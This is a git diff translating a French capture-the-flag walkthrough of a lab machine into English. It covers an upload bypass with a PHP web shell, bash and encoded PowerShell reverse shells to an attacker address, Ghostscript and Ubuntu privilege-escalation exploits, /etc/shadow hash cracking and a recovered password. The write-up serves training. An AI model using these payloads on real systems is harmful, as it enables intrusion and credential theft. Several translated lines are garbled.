@@ -28,7 +28,7 @@ layout:
 **Skills:**
 
 * Web Enumeration
-* Abusing file\_uploads outil p0wny-shell
+* Abusing file\ uploads p0wny-shell tool
 * Cracking Protected Hash Password
 * File command injection type .eps
 * Domain-Privilege-Escalation
@@ -36,20 +36,20 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (1716).png" alt=""><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (1717).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**\
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap :
+**Open Port Discovery with Nmap:**\
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.241 -oG allPorts
@@ -57,13 +57,13 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.241 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1719).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractport :**\
-Utilisation de la fonction extractport pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+**Analysis of open ports with extractport:**\
+Using the extractport function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (1720).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap :**\
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+**Port Version Scan with Nmap :**\
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p22,53,88,135,139,389,443,445,464,593,636,1801,2103,2105,2107,2179,3268,3269,3389,5985,6059,6404,6406,6407,6410,6617,6639,8080,9389 10.10.11.241 -oN targeted
@@ -81,9 +81,9 @@ nmap -sCV -p22,53,88,135,139,389,443,445,464,593,636,1801,2103,2105,2107,2179,32
 
 <figure><img src="../../../.gitbook/assets/image (1723).png" alt=""><figcaption></figcaption></figure>
 
-**Création d'Utilisateur:**
+**User creation:**
 
-Création d'un utilisateur pour établir un accès potentiel à la machine cible
+Creating a user to establish potential access to the target machine
 
 <figure><img src="../../../.gitbook/assets/image (1724).png" alt=""><figcaption></figcaption></figure>
 
@@ -93,7 +93,7 @@ Création d'un utilisateur pour établir un accès potentiel à la machine cible
 
 #### Exploitation initiale:
 
-Tentative d'exploiter une vulnérabilité de téléchargement de fichiers en insérant un fichier PHP malveillant
+Attempt to exploit a file download vulnerability by inserting a malicious PHP file
 
 ```php
 <?php
@@ -101,25 +101,25 @@ system($_GET['cmd'];
 ?>
 ```
 
-Le serveur refuse automatiquement les requêtes d'upload de fichiers possédant certaines extensions.
+The server automatically rejects upload requests for files with certain extensions.
 
 <figure><img src="../../../.gitbook/assets/image (1729).png" alt=""><figcaption></figcaption></figure>
 
 **Interception avec BurpSuite:**
 
-Utilisation de BurpSuite pour intercepter et analyser le trafic afin de comprendre les erreurs d'exploitation
+Using Burp Suite to intercept and analyze traffic to understand operating errors
 
 <figure><img src="../../../.gitbook/assets/image (1730).png" alt=""><figcaption></figcaption></figure>
 
 #### Modification de l'extension PHP :
 
-Modifier l'extension du fichier de `.php` à `.phar` dans la variable `filename`, et vous assurer que l'emplacement est accepté avec succès
+Change the file extension from `.php` to `.phar` in the `filename` variable, and make sure the location is successfully accepted
 
 <figure><img src="../../../.gitbook/assets/image (2052).png" alt=""><figcaption></figcaption></figure>
 
-**Enumeration de Répertoires:**
+**Summary of Directories:**
 
-Utilisation de Gobuster pour identifier les répertoires sur un serveur web et localiser le stockage des images médicales uploadées.
+Using Gobuster to identify directories on a web server and locate storage of uploaded medical images.
 
 ```bash
 gobuster dir -u http://10.10.11.241:8080/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 20
@@ -127,15 +127,15 @@ gobuster dir -u http://10.10.11.241:8080/ -w /usr/share/SecLists/Discovery/Web-C
 
 <figure><img src="../../../.gitbook/assets/image (1726).png" alt=""><figcaption></figcaption></figure>
 
-#### Fichier non interpreter:
+#### File not interpreted:
 
-Le contenu d'un fichier .phar n'est pas interprété.
+The contents of a.phar file are not interpreted.
 
 <figure><img src="../../../.gitbook/assets/image (2053).png" alt=""><figcaption></figcaption></figure>
 
-**Utilisation d'Outil GitHub pour Créer une Shell:**
+**Use GitHub Tool to Create Shell:**
 
-Utilisation d'un outil provenant d'un projet GitHub pour contourner les restrictions de téléchargement de fichiers PHP et obtenir un accès shell
+Using a GitHub project tool to bypass PHP file download restrictions and get shell access
 
 {% embed url="https://github.com/flozz/p0wny-shell" %}
 
@@ -147,11 +147,11 @@ Utilisation d'un outil provenant d'un projet GitHub pour contourner les restrict
 /usr/bin/bash -c 'bash -i >& /dev/tcp/10.10.15.18/444 0>&1'
 ```
 
-Exécution d'une reverse shell pour établir un accès interactif à la machine cible et obtenir un contrôle total.
+Run a shell reverse to establish interactive access to the target machine and get total control.
 
 <figure><img src="../../../.gitbook/assets/image (2055).png" alt=""><figcaption></figcaption></figure>
 
-#### Une fois que vous avez accès au serveur Linux, voici les commandes à effectuer pour le traitement en terminal :
+#### Once you have access to the Linux server, here are the commands to perform for terminal processing:
 
 ```bash
 script /dev/null -c bash
@@ -164,16 +164,16 @@ export SHELL=bash
 stty rows 44 columns 184
 ```
 
-## Surmonter les privileges (serveur Linux):
+## Privilege Escalation (Linux Server):
 
-**Identification de la version du système d'exploitation :**\
-Utiliser la commande `cat /etc/os-release` pour vérifier la version du système, noter la présence d'une ancienne version d'Ubuntu ("23.04").
+**Identification of operating system version:**\
+Use the `cat /etc/os-release` command to check the system version, note the presence of an old version of Ubuntu ("23.04").
 
 <figure><img src="../../../.gitbook/assets/image (1705).png" alt=""><figcaption></figcaption></figure>
 
-#### **Téléchargement du script pour lever les privilèges:**
+#### **Download script to remove privileges:**
 
-Télécharger le script depuis [github ](https://github.com/g1vi/CVE-2023-2640-CVE-2023-32629?source=post_page-----ce86940a895f--------------------------------)qui permet de lever les privilèges :
+Download the script from [GitHub](https://github.com/g1vi/CVE-2023-2640-CVE-2023-32629?source=post_page-----ce86940a895f--------------------------------), which allows privilege escalation:
 
 ```bash
 wget https://raw.githubusercontent.com/g1vi/CVE-2023-2640-CVE-2023-32629/main/exploit.sh
@@ -181,13 +181,13 @@ wget https://raw.githubusercontent.com/g1vi/CVE-2023-2640-CVE-2023-32629/main/ex
 
 <figure><img src="../../../.gitbook/assets/image (1706).png" alt=""><figcaption></figcaption></figure>
 
-#### **Extraction des mots de passe hashés :** Extraire les mots de passe hashés du fichier `/etc/shadow`.
+#### **Extract hash passwords:** Extract hash passwords from `/etc/shadow` file.
 
 <figure><img src="../../../.gitbook/assets/image (1707).png" alt=""><figcaption></figcaption></figure>
 
 **Crackage des mots de passe :**
 
-Utiliser l'outil John the Ripper avec une liste de mots de passe connue pour cracker les mots de passe :
+Use the John the Ripper tool with a password list known to crack passwords:
 
 ```bash
 john -w:/usr/share/wordlists/rockyou.txt hash.txt
@@ -201,25 +201,25 @@ john -w:/usr/share/wordlists/rockyou.txt hash.txt
 
 <figure><img src="../../../.gitbook/assets/image (1709).png" alt=""><figcaption></figcaption></figure>
 
-**Découverte d'une boîte mail restreinte :**
+**Discovered a restricted mailbox:**
 
-Découvrir une boîte mail qui veut recevoir un design au format .eps.
+Discover an email box that wants to receive a design in.eps format.
 
 <figure><img src="../../../.gitbook/assets/image (1710).png" alt=""><figcaption></figcaption></figure>
 
-**Exploitation de Ghostscript via un fichier .eps :**
+**Ghostscript operation via.eps file:**
 
-Utilisation d'un [exploit ](https://github.com/jakabakos/CVE-2023-36664-Ghostscript-command-injection/blob/main/CVE_2023_36664_exploit.py)GitHub basé sur [ghostscript](https://github.com/jakabakos/CVE-2023-36664-Ghostscript-command-injection/blob/main/CVE_2023_36664_exploit.py) pour exécuter du code malveillant via une extension de fichier .eps.
+Use a [GitHub exploit](https://github.com/jakabakos/CVE-2023-36664-Ghostscript-command-injection/blob/main/CVE_2023_36664_exploit.py) based on [Ghostscript](https://github.com/jakabakos/CVE-2023-36664-Ghostscript-command-injection/blob/main/CVE_2023_36664_exploit.py) to execute malicious code through an `.eps` file extension.
 
 <figure><img src="../../../.gitbook/assets/image (1659).png" alt=""><figcaption></figcaption></figure>
 
-#### Utilisation de [RevShells ](https://www.revshells.com/)pour créer le payload PowerShell :
+#### Use [RevShells](https://www.revshells.com/) to create the PowerShell payload:
 
 <figure><img src="../../../.gitbook/assets/image (1658).png" alt=""><figcaption></figcaption></figure>
 
-#### Injection du payload dans le fichier .eps :
+#### Injecting payload into.eps file:
 
-Utilisation de la commande pour injecter le payload avec la reverse shell dans le fichier .eps.
+Using the command to inject the payload with the shell reverse in the.eps file.
 
 {% code fullWidth="true" %}
 ```bash
@@ -229,53 +229,53 @@ python3 exploit.py --inject --payload "powershell -e JABjAGwAaQBlAG4AdAAgAD0AIAB
 
 <figure><img src="../../../.gitbook/assets/image (1661).png" alt=""><figcaption></figcaption></figure>
 
-#### Mise en écoute avec rlwrap:
+#### Listening with rlwrap:
 
-Configuration de la mise en écoute avec rlwrap pour attendre une connexion entrante.
+Setting the wiretapping with rlwrap to wait for an incoming connection.
 
 ```bash
 rlwrap nc -nlvp 4444
 ```
 
-#### Envoi du mail avec le fichier EPS malveillant :
+#### Sending mail with malicious EPS file:
 
 <figure><img src="../../../.gitbook/assets/image (1662).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1663).png" alt="" width="563"><figcaption></figcaption></figure>
 
-#### Découverte d'un fichier ghostscript.bat:
+#### Discovery of a ghostscript.bat file:
 
-Découverte d'un fichier ghostscript.bat contenant le mot de passe de "drbrown" : `chr!$br0wn`
+Discovery of a ghostscript.bat file containing the password of "drbrown": `chr!$br0wn`
 
 <figure><img src="../../../.gitbook/assets/image (1664).png" alt=""><figcaption></figcaption></figure>
 
-#### Première flag user.txt:
+#### First flag user.txt:
 
-Découverte et récupération de la première flag user.txt.
+Discovery and recovery of the first flag user.txt.
 
 <figure><img src="../../../.gitbook/assets/image (1665).png" alt=""><figcaption></figcaption></figure>
 
 ## Privilege Escalation Active Directory :
 
-#### Privilege Escalation en se dirigeant vers le serveur web XAMPP.
+#### Privilege Escalation by going to the XAMPP web server.
 
 <figure><img src="../../../.gitbook/assets/image (1666).png" alt=""><figcaption></figcaption></figure>
 
-#### Création d'un fichier PHP :
+#### Creating a PHP file:
 
-Création d'un fichier PHP contenant le code "this is a test".
+Create a PHP file containing the code "this is a test".
 
 ```bash
 echo "this is a test" > test.php
 ```
 
-#### Vérification du fonctionnement du serveur web :
+#### Checking the web server:
 
-Vérification que le serveur web insère correctement le fichier PHP.
+Verify that the web server correctly inserts the PHP file.
 
 <figure><img src="../../../.gitbook/assets/image (1667).png" alt=""><figcaption></figcaption></figure>
 
-#### Réinjection du fichier PHP du projet [p0wny-shell](https://github.com/flozz/p0wny-shell) :
+#### Reinject the PHP file from the [p0wny-shell](https://github.com/flozz/p0wny-shell) project:
 
 {% embed url="https://github.com/flozz/p0wny-shell" %}
 
@@ -292,7 +292,7 @@ Vérification que le serveur web insère correctement le fichier PHP.
 
 <figure><img src="../../../.gitbook/assets/image (1672).png" alt=""><figcaption></figcaption></figure>
 
-#### Mise en écoute avec rlwrap:
+#### Listening with rlwrap:
 
 ```bash
 rlwrap nc -nlvp 4444
